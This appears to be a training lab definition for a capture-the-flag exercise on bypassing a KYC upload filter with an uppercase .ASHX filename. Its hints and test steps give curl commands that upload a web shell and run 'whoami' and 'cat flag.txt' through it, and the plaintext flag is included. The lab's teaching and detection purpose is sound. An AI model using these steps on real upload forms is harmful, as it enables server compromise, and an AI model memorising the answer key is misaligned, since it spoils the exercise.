@@ -1,0 +1,186 @@
+title: "KYC Upload Filter Bypass to Web Shell"
+category: web
+difficulty: intermediate
+estimated_time: 60
+prerequisites:
+  - web-2-3-command-injection
+# By completion students will be able to:
+learning_outcomes:
+  - Test an upload form's extension filter with case variations and confirm the bypass
+  - Upload a script file into a web-accessible directory and invoke its command parameter
+  - Explain how web shell persistence works and what evidence it leaves in access logs
+  - Recommend a case-insensitive allowlist, storage outside the web root, and script-execution controls
+  - Write a detection query for script extensions uploaded to or executed from an uploads directory
+mapped_skills:
+  - web_api
+  - incident_forensics
+assessment_criteria:
+  - Submit the correct flag.
+  - Pass every automated test step in the lab manifest.
+  - Write a short incident note naming the uploaded file paths, the bypassed filter, and the command executed.
+  - Write one detection rule for script files in upload directories and one control that would have blocked execution.
+analyst_finding_required: true
+learning_concepts:
+  - unrestricted file upload
+  - extension filter bypass
+  - web shell
+  - persistence
+  - detection engineering
+competency_tags:
+  - web.upload_filter_bypass
+  - web.webshell
+  - web.persistence
+  - forensics.detection
+defensive_skills:
+  - case_insensitive_extension_allowlist
+  - store_uploads_outside_web_root
+  - disable_script_execution_in_uploads
+  - monitor_unusual_request_patterns
+  - alert_on_webshell_child_processes
+  - content_type_and_magic_byte_validation
+evidence_required:
+  - flag
+  - request_and_response
+  - command_output
+  - detection_rule
+  - interpretation
+  - report
+report_questions:
+  - Which upload request was rejected, which was accepted, and what difference in the filename caused the change?
+  - What evidence in the access log shows the uploaded file was executed rather than merely downloaded?
+  - What does the evidence not prove about the scope of the compromise?
+  - Which two controls would have prevented the file from executing even if the upload succeeded?
+  - What detection signal would you record before escalating the incident?
+mitre_attack:
+  - tactic: Initial Access
+    technique: T1190
+    technique_name: Exploit Public-Facing Application
+    detection: Alert on upload requests whose filenames change case or use script extensions such as .ashx, .aspx, .php, and .jsp.
+  - tactic: Persistence
+    technique: T1505.003
+    technique_name: Web Shell
+    detection: Alert on script files written to upload directories and on repeated requests to those files carrying a command parameter.
+  - tactic: Execution
+    technique: T1059
+    technique_name: Command and Scripting Interpreter
+    detection: Alert when the web server worker process (w3wp.exe, apache2, or nginx) spawns a shell or command interpreter.
+owner: "OpenCyberRange Curriculum"
+content_version: "1.0.0"
+reviewed_at: "2026-12-23"
+review_status: "authored 2026-12-23; static validation passed; live walkthrough pending"
+description: "A KYC upload form blocks scripts with a case-sensitive extension check. Bypass the filter with an uppercase .ASHX filename, run a command through the uploaded web shell, and write the detection and remediation note."
+visibility: public
+week: 3
+flag: "OCR{4shx_upl04d_byp4ss_p3rs1st}"
+tools:
+  - browser
+  - terminal
+  - curl
+scenario: |
+  Trailline's customer portal lets customers upload identity documents (KYC).
+  The upload form rejects files ending in .ashx because the web server would
+  execute them. The application developer checks the extension with a
+  case-sensitive string comparison and saves accepted files under the public
+  web root at /uploads/kyc/<customer>/.
+
+  You are reviewing the upload feature after a suspicious request appeared in
+  the access log. Prove whether the filter can be bypassed, upload a test
+  handler into your own customer folder, invoke it with a command parameter,
+  and recover the assessment token from the web server. Then write the
+  detection and fix the developers should ship.
+
+  This is a safe, simulated target. The uploaded handler is emulated in the
+  lab container and only returns fixed fictional command output.
+troubleshooting: "Post the customer, filename, and content fields as URL-encoded data to /kyc/upload. Lowercase .ashx is rejected by design; try the same extension in capitals. The simulated handler is only available after the upload is accepted."
+defensive_takeaways: "Validate uploads against a case-insensitive allowlist of expected file types, check the real content type and magic bytes, and rename accepted files. Store uploads outside the web root and remove execute permissions or disable script handlers for the upload directory. Alert on script extensions written to upload paths and on w3wp.exe spawning cmd.exe or PowerShell."
+difficulty_evidence: "Static walkthrough of the simulated upload form, extension filter, and test steps against the lab definition; live harness walkthrough not recorded; declared difficulty 'intermediate' retained as provisional."
+difficulty_evidence_source: validator_and_static_walkthrough
+difficulty_evidence_sample: 1
+difficulty_evidence_quality: provisional
+difficulty_evidence_reviewed_at: "2026-12-23"
+workbook: "wiki/range/webpt/CH_WEB03_Advanced_Exploitation/05_Upload_Filter_Bypass_Webshell/"
+
+hostnames:
+  - ip_offset: "21"
+    hostname: "trailline-kyc.lab"
+    description: "Trailline KYC upload portal (HTTP 8080)"
+
+topology:
+  nodes:
+    - id: "webapp"
+      label: "Trailline KYC upload portal"
+      type: "server"
+      ip_offset: "21"
+      ports: [8080]
+      services: ["http"]
+      x: 1
+      y: 1
+
+hints:
+  - text: |
+      Open http://trailline-kyc.lab:8080 and review the upload form. Try to
+      upload a file named x.ashx and read the decision in the response.
+    unlock_after_minutes: 5
+
+  - text: |
+      The filter compares the extension as text. What happens if you keep the
+      same extension but change its case? Upload x.ASHX and compare the
+      decision with x.ashx.
+    unlock_after_minutes: 12
+
+  - text: |
+      Accepted files are saved under /uploads/kyc/<customer>/<filename>. Request
+      the uploaded handler with a command parameter, for example:
+
+      curl -s "http://trailline-kyc.lab:8080/uploads/kyc/CUS-777777/y.ASHX?c=whoami"
+    unlock_after_minutes: 20
+
+  - text: |
+      Ask the handler for the flag file in the same folder:
+
+      curl -s --get --data-urlencode 'c=cat flag.txt' \
+        http://trailline-kyc.lab:8080/uploads/kyc/CUS-777777/y.ASHX
+
+      Then open /logs/incident and find the upload and execution lines.
+    unlock_after_minutes: 32
+
+test:
+  steps:
+    - name: "KYC portal health endpoint responds"
+      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}:8080/health"
+      expect: "200"
+      timeout: 20
+
+    - name: "A lowercase script extension is rejected"
+      command: >-
+        curl -s -X POST --data-urlencode 'customer=CUS-777777' --data-urlencode 'filename=x.ashx'
+        --data-urlencode 'content=probe' http://{target.webapp}:8080/kyc/upload
+      expect: "decision=rejected"
+      timeout: 20
+
+    - name: "An uppercase ASHX filename is accepted"
+      command: >-
+        curl -s -X POST --data-urlencode 'customer=CUS-777777' --data-urlencode 'filename=y.ASHX'
+        --data-urlencode 'content=probe' http://{target.webapp}:8080/kyc/upload
+      expect: "decision=accepted saved=/uploads/kyc/CUS-777777/y.ASHX"
+      timeout: 20
+
+    - name: "The uploaded handler runs commands as the web application pool"
+      command: >-
+        curl -s 'http://{target.webapp}:8080/uploads/kyc/CUS-777777/y.ASHX?c=whoami'
+      expect: "MizanPay"
+      timeout: 20
+
+    - name: "The incident access log records the accepted ASHX upload and execution"
+      command: >-
+        curl -s http://{target.webapp}:8080/logs/incident |
+        grep -o 'y.ASHX?c=whoami' | head -n 1
+      expect: "y.ASHX?c=whoami"
+      timeout: 20
+
+    - name: "The handler reads the flag file next to it"
+      command: >-
+        curl -s --get --data-urlencode 'c=cat flag.txt'
+        http://{target.webapp}:8080/uploads/kyc/CUS-777777/y.ASHX
+      expect: "OCR{4shx_upl04d_byp4ss_p3rs1st}"
+      timeout: 20
